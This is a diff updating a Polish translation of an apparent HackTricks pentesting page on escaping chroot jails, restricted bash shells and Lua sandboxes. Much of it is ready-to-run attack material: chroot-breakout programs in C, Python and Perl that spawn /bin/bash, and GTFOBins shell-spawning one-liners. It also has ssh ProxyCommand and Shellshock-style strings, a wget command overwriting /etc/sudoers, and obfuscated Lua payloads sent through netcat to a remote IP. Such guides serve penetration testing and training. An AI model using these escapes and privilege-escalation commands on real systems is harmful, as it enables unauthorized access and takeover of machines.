@@ -1,31 +1,32 @@
-# Ucieczka z Jailów
+# <span class="translation-source-anchor" id="ucieczka-z-jailów"></span><span class="translation-source-anchor" id="escaping-from-jails"></span>Ucieczka z więzień
 
 {{#include ../../banners/hacktricks-training.md}}
 
 ## **GTFOBins**
 
-**Sprawdź na stronie** [**https://gtfobins.github.io/**](https://gtfobins.github.io) **czy możesz wykonać dowolny binary z właściwością "Shell"**
+**Szukaj w** [**https://gtfobins.github.io/**](https://gtfobins.github.io) **jeśli możesz wykonać dowolny plik binarny z właściwością „Shell”**
 
-## Ucieczki z Chroot
+## <span class="translation-source-anchor" id="ucieczki-z-chroot"></span><span class="translation-source-anchor" id="chroot-escapes"></span>Ucieczki z chroota
 
-Z [wikipedii](https://en.wikipedia.org/wiki/Chroot#Limitations): Mechanizm chroot **nie jest przeznaczony do ochrony** przed celowym manipulowaniem przez **uprzywilejowanych** (**root**) **użytkowników**. W większości systemów konteksty chroot nie działają poprawnie warstwowo, a programy uruchomione w chroot **z wystarczającymi uprawnieniami mogą wykonać drugi chroot, aby się wydostać**.\
-Zwykle oznacza to, że aby uciec, musisz być rootem wewnątrz chroot.<sup>[[4]](#references)</sup>
+Z [Wikipedii](https://en.wikipedia.org/wiki/Chroot#Limitations): mechanizm chroot **nie służy do ochrony** przed celowym manipulowaniem przez **uprzywilejowanych** (**root**) **użytkowników**. W większości systemów środowiska chroot nie nakładają się prawidłowo, a programy uruchomione w chroot **z odpowiednimi uprawnieniami mogą wykonać kolejny chroot, aby się wydostać**.\
+Zwykle oznacza to, że aby się wydostać, musisz być użytkownikiem root wewnątrz chroota.<sup>[[4]](#references)</sup>
 
 > [!TIP]
-> **Tool** [**chw00t**](https://github.com/earthquake/chw00t) został utworzony w celu wykorzystania poniższych scenariuszy i ucieczki z `chroot`.<sup>[[1]](#references)[[5]](#references)</sup>
+> **Narzędzie** [**chw00t**](https://github.com/earthquake/chw00t) stworzono, aby wykorzystać poniższe scenariusze i wydostać się z `chroot`.<sup>[[1]](#references)[[5]](#references)</sup>
 
-### Root + CWD
+### <span class="translation-source-anchor" id="root--cwd"></span>Root + katalog roboczy
 
 > [!WARNING]
-> Jeśli jesteś **rootem** wewnątrz chroot, **możesz się wydostać**, tworząc **kolejny chroot**. Dzieje się tak, ponieważ 2 chrooty nie mogą współistnieć (w systemie Linux), więc jeśli utworzysz folder, a następnie **utworzysz nowy chroot** w tym nowym folderze, będąc **poza nim**, znajdziesz się teraz **poza nowym chroot**, a tym samym w systemie plików.
+> Jeśli jesteś użytkownikiem **root** wewnątrz chroota, **możesz się wydostać** , tworząc **kolejny chroot**. Dzieje się tak, ponieważ dwa chrooty nie mogą współistnieć (w Linuksie), więc jeśli utworzysz folder, a następnie **utworzysz nowy chroot** w tym folderze, będąc **poza nim**, znajdziesz się **poza nowym chrootem** , a zatem w systemie plików.
 >
-> Dzieje się tak, ponieważ zazwyczaj chroot NIE przenosi bieżącego katalogu roboczego do wskazanego katalogu, więc możesz utworzyć chroot, pozostając poza nim.<sup>[[4]](#references)[[5]](#references)</sup>
+> Dzieje się tak, ponieważ chroot zwykle NIE przenosi katalogu roboczego do wskazanego miejsca, więc możesz utworzyć chroot, ale nadal znajdować się poza nim.<sup>[[4]](#references)[[5]](#references)</sup>
 
-Zwykle nie znajdziesz binary `chroot` wewnątrz chroot jail, ale **możesz skompilować, przesłać i uruchomić** binary:
+Zwykle wewnątrz więzienia chroot nie znajdziesz pliku binarnego `chroot`, ale **możesz skompilować, przesłać i uruchomić** plik binarny:
 
 <details>
 
 <summary>C: break_chroot.c</summary>
+
 ```c
 #include <sys/stat.h>
 #include <stdlib.h>
@@ -35,55 +36,61 @@ Zwykle nie znajdziesz binary `chroot` wewnątrz chroot jail, ale **możesz skomp
 
 int main(void)
 {
-mkdir("chroot-dir", 0755);
-chroot("chroot-dir");
-for(int i = 0; i < 1000; i++) {
-chdir("..");
-}
-chroot(".");
-system("/bin/bash");
+    mkdir("chroot-dir", 0755);
+    chroot("chroot-dir");
+    for(int i = 0; i < 1000; i++) {
+        chdir("..");
+    }
+    chroot(".");
+    system("/bin/bash");
 }
 ```
+
 </details>
 
 <details>
 
 <summary>Python</summary>
+
 ```python
 #!/usr/bin/python
 import os
 os.mkdir("chroot-dir")
 os.chroot("chroot-dir")
 for i in range(1000):
-os.chdir("..")
+    os.chdir("..")
 os.chroot(".")
 os.system("/bin/bash")
 ```
+
 </details>
 
 <details>
 
 <summary>Perl</summary>
+
 ```perl
 #!/usr/bin/perl
 mkdir "chroot-dir";
 chroot "chroot-dir";
 foreach my $i (0..1000) {
-chdir ".."
+    chdir ".."
 }
 chroot ".";
 system("/bin/bash");
 ```
+
 </details>
 
-### Root + Saved fd
+### <span class="translation-source-anchor" id="root--saved-fd"></span>Root + zachowany deskryptor pliku
 
 > [!WARNING]
-> Jest to podobne do poprzedniego przypadku, ale tym razem **atakujący zapisuje deskryptor pliku bieżącego katalogu**, a następnie **tworzy chroot w nowym folderze**. Ponieważ ma on **dostęp** do tego **FD** **spoza** chroota, uzyskuje do niego dostęp i **wydostaje się**.<sup>[[4]](#references)[[5]](#references)</sup>
+> Przypadek ten jest podobny do poprzedniego, ale tutaj **atakujący zapisuje deskryptor pliku bieżącego katalogu** , a następnie **tworzy chroot w nowym folderze**. Na koniec, ponieważ ma **dostęp** do tego **deskryptora pliku** **poza** chrootem, uzyskuje do niego dostęp i **wydostaje się**.<sup>[[4]](#references)[[5]](#references)</sup>
 
 <details>
 
 <summary>C: break_chroot.c</summary>
+
 ```c
 #include <sys/stat.h>
 #include <stdlib.h>
@@ -93,68 +100,70 @@ system("/bin/bash");
 
 int main(void)
 {
-mkdir("tmpdir", 0755);
-dir_fd = open(".", O_RDONLY);
-if(chroot("tmpdir")){
-perror("chroot");
-}
-fchdir(dir_fd);
-close(dir_fd);
-for(x = 0; x < 1000; x++) chdir("..");
-chroot(".");
+    mkdir("tmpdir", 0755);
+    dir_fd = open(".", O_RDONLY);
+    if(chroot("tmpdir")){
+        perror("chroot");
+    }
+    fchdir(dir_fd);
+    close(dir_fd);
+    for(x = 0; x < 1000; x++) chdir("..");
+    chroot(".");
 }
 ```
+
 </details>
 
-### Root + Fork + UDS (Unix Domain Sockets)
+### <span class="translation-source-anchor" id="root--fork--uds-unix-domain-sockets"></span>Root + fork + UDS (gniazda domeny Unix)
 
 > [!WARNING]
-> FD może zostać przekazany przez Unix Domain Sockets, więc:
+> Deskryptory plików można przekazywać przez gniazda domeny Unix, więc:
 >
 > - Utwórz proces potomny (fork)
 > - Utwórz UDS, aby proces nadrzędny i potomny mogły się komunikować
-> - Uruchom chroot w procesie potomnym w innym folderze
-> - W procesie nadrzędnym utwórz FD folderu znajdującego się poza nowym chroot procesu potomnego
+> - Uruchom chroot w procesie potomnym w innym katalogu
+> - W procesie nadrzędnym utwórz deskryptor pliku (FD) katalogu znajdującego się poza chrootem nowego procesu potomnego
 > - Przekaż ten FD procesowi potomnemu za pomocą UDS
-> - Proces potomny wykonuje chdir do tego FD, a ponieważ znajduje się on poza jego chroot, proces wydostanie się z jaila.<sup>[[5]](#references)[[6]](#references)</sup>
+> - Proces potomny wykonuje chdir do tego FD i, ponieważ znajduje się on poza jego chrootem, wydostaje się z więzienia.<sup>[[5]](#references)[[6]](#references)</sup>
 
-### Root + Mount
+### <span class="translation-source-anchor" id="root--mount"></span>Root + montowanie
 
 > [!WARNING]
 >
-> - Zamontowanie urządzenia root (/) w folderze znajdującym się wewnątrz chroot
-> - Wykonanie chroot do tego folderu
+> - Zamontowanie urządzenia głównego (/) w katalogu wewnątrz chroota
+> - Wykonanie chroot do tego katalogu
 >
-> Jest to możliwe w Linuxie.<sup>[[5]](#references)</sup>
+> Jest to możliwe w systemie Linux.<sup>[[5]](#references)</sup>
 
 ### Root + /proc
 
 > [!WARNING]
 >
-> - Zamontuj procfs w folderze znajdującym się wewnątrz chroot (jeśli nie został jeszcze zamontowany)
-> - Poszukaj pid, który ma inną wartość root/cwd, na przykład: /proc/1/root
+> - Zamontowanie procfs w katalogu wewnątrz chroota (jeśli nie jest jeszcze zamontowany)
+> - Znajdź PID z innym wpisem root/cwd, na przykład: /proc/1/root
 > - Wykonaj chroot do tego wpisu.<sup>[[4]](#references)[[5]](#references)[[7]](#references)</sup>
 
-### Root(?) + Fork
+### Root(?) + fork
 
 > [!WARNING]
 >
-> - Utwórz Fork (proces potomny), wykonaj chroot do innego folderu znajdującego się głębiej w FS i wykonaj na nim CD
-> - Z procesu nadrzędnego przenieś folder, w którym znajduje się proces potomny, do folderu znajdującego się przed chroot procesu potomnego
-> - Ten proces potomny znajdzie się poza chroot.<sup>[[5]](#references)</sup>
+> - Utwórz fork (proces potomny), wykonaj chroot do innego katalogu położonego głębiej w systemie plików i przejdź do niego za pomocą cd
+> - Z procesu nadrzędnego przenieś katalog, w którym znajduje się proces potomny, do katalogu znajdującego się wcześniej w hierarchii niż chroot procesu potomnego
+> - Ten proces potomny znajdzie się poza chrootem.<sup>[[5]](#references)</sup>
 
 ### ptrace
 
 > [!WARNING]
 >
-> - To, czy proces może dołączyć za pomocą `ptrace`, zależy od poświadczeń, capabilities oraz włączonych modułów bezpieczeństwa, takich jak Yama; debugowanie przez tego samego użytkownika może być zatem ograniczone przez politykę systemu.<sup>[[8]](#references)</sup>
-> - Jeśli dołączenie jest dozwolone, można użyć ptrace do procesu i wykonać w nim shellcode ([zobacz ten przykład](../interesting-files-permissions/linux-capabilities.md#cap_sys_ptrace)).<sup>[[5]](#references)[[8]](#references)</sup>
+> - To, czy proces może dołączyć za pomocą `ptrace`, zależy od poświadczeń, możliwości i włączonych modułów bezpieczeństwa, takich jak Yama; dlatego debugowanie procesów tego samego użytkownika może być ograniczone przez zasady systemowe.<sup>[[8]](#references)</sup>
+> - Jeśli dołączenie jest dozwolone, możesz użyć ptrace, aby uzyskać dostęp do procesu i wykonać w nim kod powłoki ([zobacz ten przykład](../interesting-files-permissions/linux-capabilities.md#cap_sys_ptrace)).<sup>[[5]](#references)[[8]](#references)</sup>
 
-## Bash Jails
+## <span class="translation-source-anchor" id="bash-jails"></span>Więzienia Bash
 
-### Enumeration
+### <span class="translation-source-anchor" id="enumeration"></span>Rozpoznanie
 
-Uzyskaj informacje o jailu:
+Uzyskaj informacje o więzieniu:
+
 ```bash
 echo $0
 echo $SHELL
@@ -167,24 +176,30 @@ compgen -c | sort -u
 enable -a
 type -a bash sh rbash ssh vi vim less more man awk find tar zip git scp script 2>/dev/null
 ```
-### Modyfikowanie PATH
 
-Sprawdź, czy możesz modyfikować zmienną środowiskową PATH.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="modyfikowanie-path"></span><span class="translation-source-anchor" id="modify-path"></span>Modyfikacja PATH
+
+Sprawdź, czy możesz zmodyfikować zmienną środowiskową PATH.<sup>[[2]](#references)</sup>
+
 ```bash
 echo $PATH #See the path of the executables that you can use
 PATH=/usr/local/sbin:/usr/sbin:/sbin:/usr/local/bin:/usr/bin:/bin #Try to change the path
 echo /home/* #List directory
 ```
-### Używanie vim
 
-Jeśli Vim jest dostępny, ustaw jego opcję `shell` na powłokę, którą możesz wykonać, i wywołaj `:shell`.<sup>[[10]](#references)</sup>
+### <span class="translation-source-anchor" id="używanie-vim"></span><span class="translation-source-anchor" id="using-vim"></span>Używanie Vima
+
+Jeśli Vim jest dostępny, ustaw jego opcję `shell` na powłokę, którą możesz uruchomić, i wywołaj `:shell`.<sup>[[10]](#references)</sup>
+
 ```bash
 :set shell=/bin/sh
 :shell
 ```
-### Programy stronicujące i przeglądarki pomocy
 
-Wiele ograniczonych środowisk nadal udostępnia **programy stronicujące** lub **przeglądarki pomocy**. Zwykle łatwiej je wykorzystać niż próbować odbudować `PATH`.
+### <span class="translation-source-anchor" id="pagers-and-help-viewers"></span>Programy stronicujące i przeglądarki pomocy
+
+W wielu środowiskach z ograniczeniami nadal dostępne są **programy stronicujące** lub **przeglądarki pomocy** . Zwykle łatwiej je wykorzystać niż próbować odbudować `PATH`.
+
 ```bash
 less /etc/hosts
 !/bin/sh
@@ -194,15 +209,19 @@ man man
 
 man '-H/bin/sh #' man
 ```
-Jeśli dostępne jest `git`, jego opcja `--paginate` wysyła dane wyjściowe do `less` lub `$PAGER`, co jest przydatne, gdy dostępny jest pager escape.<sup>[[9]](#references)</sup>
+
+Jeśli dostępne jest `git`, jego opcja `--paginate` wysyła dane wyjściowe do `less` lub `$PAGER`, co jest przydatne, gdy można uciec z programu stronicującego.<sup>[[9]](#references)</sup>
+
 ```bash
 PAGER='/bin/sh -c "exec sh 0<&1"' git -p help
 # Or: git help config
 # Then inside the pager: !/bin/sh
 ```
-### Typowe one-linery GTFOBins
 
-Gdy już wiesz, które pliki binarne są dostępne, najpierw przetestuj oczywiste sposoby uruchamiania shellu:
+### <span class="translation-source-anchor" id="typowe-one-linery-gtfobins"></span><span class="translation-source-anchor" id="common-gtfobins-one-liners"></span>Popularne jednolinijkowe polecenia GTFOBins
+
+Gdy już wiesz, które pliki binarne są dostępne, najpierw przetestuj oczywiste sposoby uruchamiania powłoki:
+
 ```bash
 awk 'BEGIN {system("/bin/sh")}'
 find . -exec /bin/sh \; -quit
@@ -211,58 +230,69 @@ zip /tmp/zip.zip /etc/hosts -T --unzip-command='sh -c /bin/sh'
 script /dev/null -c bash
 ssh localhost /bin/sh
 ```
-Jeśli możesz tylko **wstrzykiwać argumenty** do dozwolonego polecenia (zamiast uruchamiać je bez ograniczeń), sprawdź również **GTFOArgs**.<sup>[[17]](#references)</sup>
 
-### Tworzenie skryptu
+Jeśli możesz jedynie **wstrzykiwać argumenty** do dozwolonego polecenia (zamiast uruchamiać je bez ograniczeń), sprawdź też **GTFOArgs**.<sup>[[17]](#references)</sup>
 
-Sprawdź, czy możesz utworzyć plik wykonywalny z zawartością _/bin/bash_
+### <span class="translation-source-anchor" id="tworzenie-skryptu"></span><span class="translation-source-anchor" id="create-script"></span>Utwórz skrypt
+
+Sprawdź, czy możesz utworzyć plik wykonywalny o treści _/bin/bash_
+
 ```bash
 red /bin/bash
 > w wx/path #Write /bin/bash in a writable and executable path
 ```
-### Uzyskaj bash przez SSH
 
-Jeśli uzyskujesz dostęp przez ssh, często możesz poprosić serwer o wykonanie **innego programu** zamiast ograniczonej powłoki logowania.<sup>[[14]](#references)</sup>
+### <span class="translation-source-anchor" id="uzyskaj-bash-przez-ssh"></span><span class="translation-source-anchor" id="get-bash-from-ssh"></span>Uruchom Bash przez SSH
+
+Jeśli łączysz się przez SSH, często możesz poprosić serwer o uruchomienie **innego programu** zamiast ograniczonej powłoki logowania.<sup>[[14]](#references)</sup>
+
 ```bash
 ssh -t user@<IP> bash # Get directly an interactive shell
 ssh user@<IP> -t "/bin/sh"
 ssh user@<IP> -t "bash --noprofile -i"
 ssh user@<IP> -t "() { :; }; sh -i "
 ```
-Jeśli `ssh` jest jednym z nielicznych lokalnie dozwolonych plików binarnych, pamiętaj, że może być również nadużywany jako **GTFOBin**; jego opcje `LocalCommand` i `ProxyCommand` wykonują lokalnie skonfigurowane polecenia pomocnicze.<sup>[[14]](#references)[[15]](#references)</sup>
+
+Jeśli `ssh` jest jednym z nielicznych lokalnie dozwolonych plików binarnych, pamiętaj, że można go też wykorzystać jako **GTFOBin**; jego opcje `LocalCommand` i `ProxyCommand` uruchamiają lokalnie skonfigurowane polecenia pomocnicze.<sup>[[14]](#references)[[15]](#references)</sup>
+
 ```bash
 ssh localhost /bin/sh
 ssh -o PermitLocalCommand=yes -o LocalCommand=/bin/sh localhost
 ssh -o ProxyCommand=';/bin/sh 0<&2 1>&2' x
 ```
-### Declare
 
-W Bash nameref przekierowuje przypisania do innej zmiennej, natomiast dodanie elementu do `BASH_CMDS` dodaje dane polecenie do wewnętrznej tablicy skrótów poleceń Bash.<sup>[[11]](#references)[[12]](#references)</sup>
+### <span class="translation-source-anchor" id="declare"></span>Deklaracja
+
+W Bashu nameref przekierowuje przypisania do innej zmiennej, a dodanie elementu do `BASH_CMDS` umieszcza dane polecenie w wewnętrznej tablicy skrótów poleceń Basha.<sup>[[11]](#references)[[12]](#references)</sup>
+
 ```bash
 declare -n PATH; export PATH=/bin;bash -i
 
 BASH_CMDS[shell]=/bin/bash;shell -i
 ```
+
 ### Wget
 
-Opcja `-O` programu Wget zapisuje pobraną zawartość do określonego pliku wyjściowego; jeśli ta ścieżka jest zapisywalna, można w ten sposób nadpisać plik taki jak `/etc/sudoers`.<sup>[[13]](#references)</sup>
+Opcja `-O` programu Wget zapisuje pobraną zawartość do wskazanego pliku wyjściowego; jeśli można zapisywać pod tą ścieżką, można w ten sposób nadpisać plik, taki jak `/etc/sudoers`.<sup>[[13]](#references)</sup>
+
 ```bash
 wget http://127.0.0.1:8080/sudoers -O /etc/sudoers
 ```
-### Ograniczone wrappery shell (`git-shell`, `rssh`, `lshell`)
 
-Niektóre środowiska nie uruchamiają zwykłego `rbash`, lecz wrappery takie jak `git-shell`, `rssh` lub `lshell`:
+### <span class="translation-source-anchor" id="ograniczone-wrappery-shell-git-shell-rssh-lshell"></span><span class="translation-source-anchor" id="restricted-shell-wrappers-git-shell-rssh-lshell"></span>Ograniczone powłoki opakowujące (`git-shell`, `rssh`, `lshell`)
 
-- `git-shell` akceptuje wyłącznie polecenia Git po stronie serwera oraz wszystko, co znajduje się w `~/git-shell-commands/`. Jeśli ten katalog istnieje, uruchom `help`, aby wyświetlić listę dozwolonych niestandardowych akcji. Jeśli możesz tam **zapisywać**, każdy plik wykonywalny umieszczony w tym katalogu stanie się dostępny.<sup>[[3]](#references)</sup>
-- `rssh` / `lshell` zwykle zezwalają wyłącznie na operacje `scp`, `sftp`, `rsync` lub operacje w stylu Git. W takich przypadkach najpierw skup się na **prymitywach zapisu plików**: prześlij `authorized_keys`, plik startowy shell lub skrypt pomocniczy do lokalizacji, w której można zapisywać, a następnie połącz się ponownie za pomocą `ssh -t ...`.
-- Jeśli wrapper filtruje tylko wiersz poleceń, wylicz dostępne pliki binarne, a następnie przejdź do **GTFOBins / GTFOArgs**.
+Niektóre środowiska nie uruchamiają zwykłego `rbash`, lecz **powłoki opakowujące** , takie jak `git-shell`, `rssh` lub `lshell`:
 
-### Inne triki
+- `git-shell` akceptuje wyłącznie serwerowe polecenia Git oraz polecenia znajdujące się w `~/git-shell-commands/`. Jeśli ten katalog istnieje, uruchom `help`, aby wyświetlić dozwolone działania niestandardowe. Jeśli możesz tam **zapisywać** , każdy plik wykonywalny umieszczony w tym katalogu będzie dostępny.<sup>[[3]](#references)</sup>
+- `rssh` / `lshell` zazwyczaj zezwalają wyłącznie na operacje `scp`, `sftp`, `rsync` lub operacje w stylu Git. W takich przypadkach najpierw skup się na **możliwościach zapisu plików** : prześlij `authorized_keys`, plik startowy powłoki lub skrypt pomocniczy do lokalizacji, w której można zapisywać, a następnie połącz się ponownie za pomocą `ssh -t ...`.
+- Jeśli powłoka opakowująca filtruje tylko wiersz poleceń, wyświetl dostępne pliki binarne, a następnie wróć do **GTFOBins / GTFOArgs**.
 
-Sprawdź również:
+### <span class="translation-source-anchor" id="inne-triki"></span><span class="translation-source-anchor" id="other-tricks"></span>Inne sztuczki
 
-- [**Fireshell Security - Restricted Linux Shell Escaping Techniques**](https://fireshellsecurity.team/restricted-linux-shell-escaping-techniques/)
-- [**SANS - Escaping Restricted Linux Shells**](https://www.sans.org/blog/escaping-restricted-linux-shells)
+Sprawdź też:
+
+- [**Fireshell Security — techniki ucieczki z ograniczonej powłoki systemu Linux**](https://fireshellsecurity.team/restricted-linux-shell-escaping-techniques/)
+- [**SANS — ucieczka z ograniczonych powłok systemu Linux**](https://www.sans.org/blog/escaping-restricted-linux-shells)
 - [**GTFOBins**](https://gtfobins.org/)
 - [**GTFOArgs**](https://gtfoargs.github.io/)
 
@@ -272,33 +302,40 @@ Sprawdź również:
 ../linux-basics/bypass-linux-restrictions/
 {{#endref}}
 
-## Python Jails
+## <span class="translation-source-anchor" id="python-jails"></span>Pułapki Pythona
 
-Triki dotyczące escaping z Python Jails znajdują się na następującej stronie:
+Sposoby ucieczki z pułapek Pythona znajdziesz na tej stronie:
 
 
 {{#ref}}
 ../../generic-methodologies-and-resources/python/bypass-python-sandboxes/
 {{#endref}}
 
-## Lua Jails
+## <span class="translation-source-anchor" id="lua-jails"></span>Pułapki Lua
 
-Na tej stronie znajdziesz globalne funkcje, do których masz dostęp wewnątrz Lua: [https://www.gammon.com.au/scripts/doc.php?general=lua_base](https://www.gammon.com.au/scripts/doc.php?general=lua_base).<sup>[[16]](#references)</sup>
+Na tej stronie znajdziesz funkcje globalne, do których masz dostęp w Lua: [https://www.gammon.com.au/scripts/doc.php?general=lua_base](https://www.gammon.com.au/scripts/doc.php?general=lua_base).<sup>[[16]](#references)</sup>
 
-Standardowe funkcje `load`, `string.char` i `os.execute` mogą zbudować i uruchomić ten fragment kodu, jeśli są dostępne.<sup>[[16]](#references)</sup>
+Standardowe funkcje `load`, `string.char` i `os.execute` mogą tworzyć i uruchamiać ten fragment kodu, jeśli są dostępne.<sup>[[16]](#references)</sup>
+
 ```bash
 load(string.char(0x6f,0x73,0x2e,0x65,0x78,0x65,0x63,0x75,0x74,0x65,0x28,0x27,0x6c,0x73,0x27,0x29))()
 ```
-Funkcję tabeli można również pobrać za pomocą `rawget` zamiast składni kropkowej.<sup>[[16]](#references)</sup>
+
+Funkcję z tabeli można też pobrać za pomocą `rawget` zamiast składni z kropką.<sup>[[16]](#references)</sup>
+
 ```bash
 print(string.char(0x41, 0x42))
 print(rawget(string, "char")(0x41, 0x42))
 ```
+
 Użyj `pairs`, aby wyliczyć elementy tabeli biblioteki.<sup>[[16]](#references)</sup>
+
 ```bash
 for k,v in pairs(string) do print(k,v) end
 ```
-Kolejność, w której `pairs` wylicza indeksy tabeli, jest nieokreślona, więc nie należy zakładać, że konkretna funkcja pojawi się jako pierwsza. Jeśli chcesz wykonać jedną konkretną funkcję, możesz przeprowadzić brute force attack, wczytując różne środowiska Lua i wywołując pierwszą funkcję biblioteki.<sup>[[16]](#references)</sup>
+
+Kolejność, w jakiej `pairs` wylicza indeksy tabeli, nie jest określona, więc nie zakładaj, że konkretna funkcja pojawi się jako pierwsza. Jeśli chcesz wykonać jedną konkretną funkcję, możesz przeprowadzić atak brute force, ładując różne środowiska Lua i wywołując pierwszą funkcję biblioteki.<sup>[[16]](#references)</sup>
+
 ```bash
 #In this scenario you could BF the victim that is generating a new lua environment
 #for every interaction with the following line and when you are lucky
@@ -309,28 +346,31 @@ for k,chr in pairs(string) do print(chr(0x6f,0x73,0x2e,0x65,0x78)) end
 #and "char" from string library, and the use both to execute a command
 for i in seq 1000; do echo "for k1,chr in pairs(string) do for k2,exec in pairs(os) do print(k1,k2) print(exec(chr(0x6f,0x73,0x2e,0x65,0x78,0x65,0x63,0x75,0x74,0x65,0x28,0x27,0x6c,0x73,0x27,0x29))) break end break end" | nc 10.10.10.10 10006 | grep -A5 "Code: char"; done
 ```
-**Uzyskaj interaktywny lua shell**: Jeśli znajdujesz się w ograniczonym lua shellu, możesz uzyskać nowy lua shell (i miejmy nadzieję, że nieograniczony), wywołując `debug.debug()`, co uruchamia tryb interaktywny.<sup>[[16]](#references)</sup>
+
+**Uzyskanie interaktywnej powłoki Lua**: Jeśli korzystasz z ograniczonej powłoki Lua, możesz uzyskać nową powłokę Lua (miejmy nadzieję, bez ograniczeń), wywołując `debug.debug()`, które uruchamia tryb interaktywny.<sup>[[16]](#references)</sup>
+
 ```bash
 debug.debug()
 ```
+
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Chw00t: Jak wydostać się z różnych rozwiązań chroot (Bucsay Balazs, prezentacja i slajdy DeepSec)](https://www.youtube.com/watch?v=UO618TeyCWo)
-- [2] [Podręcznik GNU Bash Reference Manual – Restricted Shell](https://www.gnu.org/software/bash/manual/html_node/The-Restricted-Shell.html)
-- [3] [git-shell – Dokumentacja Git](https://git-scm.com/docs/git-shell)
-- [4] [chroot(2) – strona podręcznika Linux](https://man7.org/linux/man-pages/man2/chroot.2.html)
-- [5] [chw00t – narzędzie do chroot escape](https://github.com/earthquake/chw00t)
-- [6] [unix(7) – strona podręcznika Linux](https://man7.org/linux/man-pages/man7/unix.7.html)
-- [7] [proc_pid_root(5) – strona podręcznika Linux](https://man7.org/linux/man-pages/man5/proc_pid_root.5.html)
-- [8] [ptrace(2) – strona podręcznika Linux](https://man7.org/linux/man-pages/man2/ptrace.2.html)
-- [9] [git – Dokumentacja Git](https://git-scm.com/docs/git)
-- [10] [:shell – dokumentacja Vim](https://vimhelp.org/various.txt.html#%3Ashell)
-- [11] [Wbudowane elementy Bash – Podręcznik GNU Bash Reference Manual](https://www.gnu.org/software/bash/manual/html_node/Bash-Builtins.html)
-- [12] [Zmienne Bash – Podręcznik GNU Bash Reference Manual](https://www.gnu.org/software/bash/manual/html_node/Bash-Variables.html)
+- [1] [Chw00t: jak wydostać się z różnych rozwiązań chroot (Bucsay Balazs, prezentacja i slajdy DeepSec)](https://www.youtube.com/watch?v=UO618TeyCWo)
+- [2] [Podręcznik GNU Bash — ograniczona powłoka](https://www.gnu.org/software/bash/manual/html_node/The-Restricted-Shell.html)
+- [3] [git-shell – Git Documentation](https://git-scm.com/docs/git-shell)
+- [4] [chroot(2) — strona podręcznika systemu Linux](https://man7.org/linux/man-pages/man2/chroot.2.html)
+- [5] [chw00t — narzędzie do ucieczki z chroot](https://github.com/earthquake/chw00t)
+- [6] [unix(7) — strona podręcznika systemu Linux](https://man7.org/linux/man-pages/man7/unix.7.html)
+- [7] [proc_pid_root(5) — strona podręcznika systemu Linux](https://man7.org/linux/man-pages/man5/proc_pid_root.5.html)
+- [8] [ptrace(2) — strona podręcznika systemu Linux](https://man7.org/linux/man-pages/man2/ptrace.2.html)
+- [9] [git – Git Documentation](https://git-scm.com/docs/git)
+- [10] [:shell — dokumentacja Vim](https://vimhelp.org/various.txt.html#%3Ashell)
+- [11] [Wbudowane polecenia Bash – podręcznik GNU Bash](https://www.gnu.org/software/bash/manual/html_node/Bash-Builtins.html)
+- [12] [Zmienne Bash – podręcznik GNU Bash](https://www.gnu.org/software/bash/manual/html_node/Bash-Variables.html)
 - [13] [Podręcznik GNU Wget](https://www.gnu.org/software/wget/manual/wget.html)
 - [14] [ssh(1) – strona podręcznika OpenBSD](https://man.openbsd.org/ssh)
 - [15] [ssh_config(5) – strona podręcznika OpenBSD](https://man.openbsd.org/ssh_config)
-- [16] [Podręcznik referencyjny Lua 5.4](https://www.lua.org/manual/5.4/manual.html)
-- [17] [GTFOArgs: Lista wektorów exploitacji Argument Injection](https://gtfoargs.github.io/)
+- [16] [Podręcznik języka Lua 5.4](https://www.lua.org/manual/5.4/manual.html)
+- [17] [GTFOArgs: lista wektorów wykorzystania wstrzyknięcia argumentów](https://gtfoargs.github.io/)
 
 {{#include ../../banners/hacktricks-training.md}}
